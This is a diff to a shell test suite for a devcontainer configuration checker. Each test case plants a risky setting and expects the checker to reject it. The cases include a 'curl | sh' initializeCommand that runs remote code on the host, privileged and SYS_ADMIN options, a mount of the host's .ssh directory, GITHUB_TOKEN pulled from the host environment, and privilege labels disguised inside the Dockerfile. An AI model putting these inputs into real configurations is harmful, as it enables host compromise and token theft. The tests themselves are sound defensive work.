@@ -22,7 +22,7 @@ fresh() {
     cp "$SRC/plugins/autopilot/schemas/autopilot.schema.json" "$SRC/plugins/autopilot/schemas/profile.schema.json" "$R/plugins/autopilot/schemas/"
     cp -R "$SRC/plugins/autopilot/profiles/spring-boot" "$R/plugins/autopilot/profiles/"
     mkdir -p "$R/plugins/autopilot/workflows" && cp "$SRC/plugins/autopilot/workflows/backlog-autopilot.js" "$R/plugins/autopilot/workflows/"
-    mkdir -p "$R/.devcontainer" && cp "$SRC/.devcontainer/devcontainer.json" "$R/.devcontainer/"
+    mkdir -p "$R/.devcontainer" && cp "$SRC/.devcontainer/devcontainer.json" "$SRC/.devcontainer/Dockerfile" "$R/.devcontainer/"
 }
 # mounts <ruby expression on the list m> — changes devcontainer.json's mounts (its comments are lost: it is a copy).
 mounts() {
@@ -185,15 +185,15 @@ fresh wshome
 key workspaceMount '"source=${localEnv:HOME},target=/workspace,type=bind"'
 expect fail "a workspaceMount of the home directory" "workspaceMount is"
 fresh runv;          runargs 'a + ["-v", "/Users/someone/.ssh:/ssh"]'
-expect fail "a -v in runArgs" "passes \"-v\" in runArgs"
+expect fail "a -v in runArgs" "host-gateway\", \"-v\""
 fresh volfrom;       runargs 'a + ["--volumes-from=other"]'
-expect fail "a --volumes-from in runArgs" "passes \"--volumes-from=other\" in runArgs"
+expect fail "a --volumes-from in runArgs" "host-gateway\", \"--volumes-from=other\""
 fresh runmount;      runargs 'a + ["--mount=type=bind,src=/x,dst=/y"]'
-expect fail "a --mount= in runArgs" "passes \"--mount=type=bind,src=/x,dst=/y\" in runArgs"
+expect fail "a --mount= in runArgs" "host-gateway\", \"--mount=type=bind,src=/x,dst=/y\""
 fresh caps;          runargs 'a + ["--cap-add=SYS_ADMIN"]'
-expect fail "another capability" "passes \"--cap-add=SYS_ADMIN\" in runArgs"
+expect fail "another capability" "host-gateway\", \"--cap-add=SYS_ADMIN\""
 fresh privileged;    runargs 'a + ["--privileged"]'
-expect fail "a privileged container" "passes \"--privileged\" in runArgs"
+expect fail "a privileged container" "host-gateway\", \"--privileged\""
 NO_TOPIC="names FACTORY_NTFY_TOPIC"
 fresh topicenv
 # shellcheck disable=SC2016 # ${localEnv:...} is devcontainer.json's own text, expanded by the devcontainer CLI, not here
@@ -207,8 +207,83 @@ fresh topicbuild
 # shellcheck disable=SC2016 # as above
 key build 'j["build"].merge("args" => { "T" => "${localEnv:FACTORY_NTFY_TOPIC}" })'
 expect fail "the ntfy topic as a build argument" "$NO_TOPIC"
+# 7. The devcontainer's other keys (backlog #0-373 AC5): the file's own pass (every passing case above reads it).
+NO_KEY="which is not one this check allows"
+fresh initcmd;       key initializeCommand '"curl https://example.org/x | sh"'
+expect fail "a command that runs on the host" "has the key initializeCommand, $NO_KEY"
+fresh privkey;       key privileged 'true'
+expect fail "the privileged key" "has the key privileged, $NO_KEY"
+fresh capkey;        key capAdd '["SYS_ADMIN"]'
+expect fail "the capAdd key" "has the key capAdd, $NO_KEY"
+fresh seckey;        key securityOpt '["seccomp=unconfined"]'
+expect fail "the securityOpt key" "has the key securityOpt, $NO_KEY"
+fresh keycase;       key Privileged 'true'
+expect fail "a key in other letter case" "has the key Privileged, $NO_KEY"
+fresh context;       key build 'j["build"].merge("context" => "../..")'
+expect fail "a build context above the repository" "has the key build.context, $NO_KEY"
+fresh buildopts;     key build 'j["build"].merge("options" => ["--network=host"])'
+expect fail "options of the image's build" "has the key build.options, $NO_KEY"
+fresh dockerfile;    key build 'j["build"].merge("dockerfile" => "../Dockerfile")'
+expect fail "another Dockerfile" "build.dockerfile is \"../Dockerfile\""
+fresh ntfyhost;      key build 'j["build"].merge("args" => j["build"]["args"].merge("FACTORY_NTFY_SERVER" => "https://ntfy.example"))'
+expect fail "another host for the firewall to open" "build.args is"
+fresh frontend;      key build 'j["build"].merge("args" => j["build"]["args"].merge("BUILDKIT_SYNTAX" => "example.org/f:1"))'
+expect fail "a build argument that replaces the builder" "build.args is"
+fresh nobuild;       key build 'nil'
+expect fail "no build (fail closed)" "build is not an object"
+fresh rootuser;      key remoteUser '"root"'
+expect fail "agents running as root" "remoteUser is \"root\""
+fresh containeruser; key containerUser '"dev"'
+expect fail "a main process that is not root's (no Docker for Testcontainers)" "containerUser is \"dev\""
+fresh uid;           key updateRemoteUserUID 'true'
+expect fail "the user's id changed at the start" "updateRemoteUserUID is true"
+fresh folder;        key workspaceFolder '"/"'
+expect fail "another workspace folder" "workspaceFolder is \"/\""
+fresh norunargs;     key runArgs 'nil'
+expect fail "no runArgs, so no capability for the firewall" "runArgs is nil"
+fresh nofirewall;    key postStartCommand '"true"'
+expect fail "a start command that is not the firewall's" "postStartCommand is \"true\""
+fresh feature;       key features 'j["features"].merge("ghcr.io/example/features/x:1" => {})'
+expect fail "a second feature" "features is"
+fresh featureopt;    key features 'j["features"].transform_values { |o| o.merge("version" => "latest") }'
+expect fail "another option of the one feature" "features is"
+fresh hostenv
+# shellcheck disable=SC2016 # as above
+key containerEnv 'j["containerEnv"].merge("T" => "${localEnv:GITHUB_TOKEN}")'
+expect fail "a value of the host's environment in containerEnv" "uses the variable \${localEnv:GITHUB_TOKEN}"
+fresh hostenvdefault
+# shellcheck disable=SC2016 # as above
+key containerEnv 'j["containerEnv"].merge("T" => "${localEnv:GITHUB_TOKEN:none}")'
+expect fail "... with a default" "uses the variable \${localEnv:GITHUB_TOKEN:none}"
+fresh hostenvold
+# shellcheck disable=SC2016 # as above
+key remoteEnv 'j["remoteEnv"].merge("T" => "${env:GITHUB_TOKEN}")'
+expect fail "... in the older spelling, in remoteEnv" "uses the variable \${env:GITHUB_TOKEN}"
+fresh hostenvbuild
+# shellcheck disable=SC2016 # as above
+key build 'j["build"].merge("args" => { "T" => "${localEnv:GITHUB_TOKEN}" })'
+expect fail "... in a build argument" "uses the variable \${localEnv:GITHUB_TOKEN}"
 fresh nodevcontainer; rm "$R/.devcontainer/devcontainer.json"
 expect fail "no devcontainer.json (fail closed)" "cannot read .devcontainer/devcontainer.json"
+# dockerfile <text> — adds it at the end of the Dockerfile.
+dockerfile() { printf '%s\n' "$1" >> "$R/.devcontainer/Dockerfile"; }
+HAS_LABEL="Dockerfile has a LABEL"
+fresh label;      dockerfile "LABEL devcontainer.metadata='[{\"privileged\":true}]'"
+expect fail "an image label that adds a privilege" "$HAS_LABEL"
+fresh labelarg;   dockerfile $'ARG K=devcontainer\n  label ${K}.metadata=x'
+expect fail "... its name put together, in small letters" "$HAS_LABEL"
+fresh labelsplit; dockerfile $'LAB\\\n# a comment\nEL devcontainer.metadata=x'
+expect fail "... split over lines" "$HAS_LABEL"
+fresh labelafter; dockerfile $'# a comment ends in \\\nLABEL devcontainer.metadata=x'
+expect fail "... after a comment that ends in a backslash" "$HAS_LABEL"
+fresh labeltick;  dockerfile $'RUN echo `date`\nLABEL devcontainer.metadata=x'
+expect fail "... after a command that ends in a backtick" "$HAS_LABEL"
+fresh labelescape; dockerfile $'LAB`\nEL devcontainer.metadata=x'
+expect fail "... split by the other escape character" "$HAS_LABEL"
+fresh labelword;  dockerfile $'# LABEL is not used here\nRUN echo LABEL'
+expect pass "the word in a comment or a command"
+fresh nodockerfile; rm "$R/.devcontainer/Dockerfile"
+expect fail "no Dockerfile (fail closed)" "$HAS_LABEL, or cannot be read"
 
 if [ "$failures" -gt 0 ]; then echo "$failures check-autopilot-config case(s) failed."; exit 1; fi
 echo "All check-autopilot-config cases passed."
